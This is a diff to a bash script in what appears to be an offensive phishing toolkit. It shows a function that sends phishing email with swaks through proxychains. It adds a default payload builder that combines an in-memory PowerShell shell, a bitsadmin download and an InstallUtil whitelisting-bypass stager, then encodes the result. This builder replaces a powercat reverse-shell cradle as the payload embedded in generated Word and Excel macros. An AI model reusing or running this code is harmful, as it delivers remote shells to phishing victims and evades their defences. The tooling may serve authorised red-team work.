@@ -182,12 +182,19 @@ send_phishing_email() {
     ${proxychain_command}swaks -t $target_email --from $sender_email $attach_type_option $attachment_option --header "$email_header" --body @email_body.txt $swaks_additional_options --server $smtp_server $smtp_authentication
 }
 
+get_default_phising_command() {
+    local target_architecture=x86
+    local force_download=true
+    local windows_download_type=bitsadmin
+    set_powershell_interactive_shell_memory
+    get_installutil_bypass_stager
+    cmd=$(encode_powershell "$output_cmd")
+    echo "$cmd"
+}
+
 get_word_macro() {
     if [[ -z $cmd ]]; then
-        background_shell=false
-        cmd=$(get_powercat_reverse_shell)
-        cmd=$(convert_to_cradle "$cmd")
-        cmd=$(encode_powershell "$cmd")
+        get_default_phising_command
     fi
     cp $SCRIPTDIR/../python/generate_macro.py .
     python3 generate_macro.py doc "$cmd" $((RANDOM % 26))
@@ -196,10 +203,7 @@ get_word_macro() {
 
 get_xls_macro() {
     if [[ -z $cmd ]]; then
-        background_shell=false
-        cmd=$(get_powercat_reverse_shell)
-        cmd=$(convert_to_cradle "$cmd")
-        cmd=$(encode_powershell "$cmd")
+        get_default_phising_command
     fi
     cp $SCRIPTDIR/../python/generate_macro.py .
     python3 generate_macro.py xls "$cmd" $((RANDOM % 26))
